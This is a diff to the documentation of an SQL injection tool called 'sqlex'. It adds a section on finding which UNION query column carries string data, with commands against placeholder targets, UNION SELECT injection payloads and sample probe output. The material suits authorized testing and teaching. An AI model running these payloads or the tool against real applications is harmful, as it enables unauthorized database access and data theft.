@@ -276,6 +276,54 @@ empty result set — on resembling the known-false page rather than the known-tr
 The payload is stripped out of the body before the error signatures are matched, so a
 target that echoes the injected value back does not match on its own `SELECT`.
 
+### Which column carries text
+
+A width proved with `NULL`s carries nothing — `NULL` fits every column type, which is why
+it works for counting. To move data you need a column whose type accepts a string *and*
+which the application renders. `--union-char` finds it (and runs the count itself, so
+`--union-cols` is implied):
+
+```sh
+sqlex -u "http://target/filter?category=Gifts" -b --union-char
+```
+
+```
+[INFO] query returns 3 columns
+[INFO] column 2 carries string data (value 'kQmWfa' rendered in the response)
+[INFO] union payload: ' UNION SELECT NULL,'kQmWfa',NULL--
+```
+
+It walks the columns, putting a string literal in one position at a time and `NULL` in the
+rest, and sorts each position into one of three outcomes:
+
+| Outcome | Meaning |
+| --- | --- |
+| `visible` | the query parsed **and** the value came back in the body — usable |
+| `parsed` | the column's type took the string, but the application never printed it |
+| `rejected` | the query did not run: the column is not string-compatible |
+
+The `parsed`-but-not-`visible` distinction is the one that matters in practice. A numeric
+primary key sitting in the projection will happily accept a string on a lenient back end,
+and a payload built on it produces a perfectly valid query that returns nothing you can
+see. Those positions are reported separately and never offered as the answer.
+
+`--union-value` pins the string instead of generating a random token, for when something
+outside the tool has to recognise it:
+
+```sh
+sqlex -u "http://target/filter?category=Gifts" -b --union-char --union-value 'yZPgAd'
+```
+
+`-v 2` shows every position:
+
+```
+  [PROBE] col 1  ' UNION SELECT 'yZPgAd',NULL,NULL--    HTTP 500   2572 bytes  rejected (HTTP 500)
+  [PROBE] col 2  ' UNION SELECT NULL,'yZPgAd',NULL--    HTTP 200   5192 bytes  visible
+  [PROBE] col 3  ' UNION SELECT NULL,NULL,'yZPgAd'--    HTTP 500   2572 bytes  rejected (HTTP 500)
+```
+
+Costs one request per column on top of the count.
+
 ### When it refuses
 
 A ramp only counts if it actually found a boundary. If every `ORDER BY` ordinal up to the
@@ -307,8 +355,8 @@ sqlex -u "http://target/product?id=1" -b --union-cols --suffix '-- '
 - It needs no boolean oracle, so it still works on a target where detection only
   produced a time-based vector and inference would be too slow to be worth running.
 - The count is the *first* step of a UNION attack, not the whole attack: `sqlex` extracts
-  data by inference, not by UNION. What `--union-cols` gives you is the padded payload to
-  carry the attack on by hand.
+  data by inference, not by UNION. What `--union-cols` and `--union-char` give you is a
+  payload with a working slot in it, ready to carry the attack on by hand.
 
 ### Speed up extraction
 
@@ -984,6 +1032,8 @@ you have closed the terminal.
 | `--stop` | | Last row |
 | `--union-cols` | | Column count of the vulnerable query (UNION attack step 1) |
 | `--union-cols-max` | | Highest width both ramps will probe (default 30) |
+| `--union-char` | | Which columns carry string data (step 2; implies `--union-cols`) |
+| `--union-value` | | Pin the probe string instead of a random token |
 
 ### Evasion
 
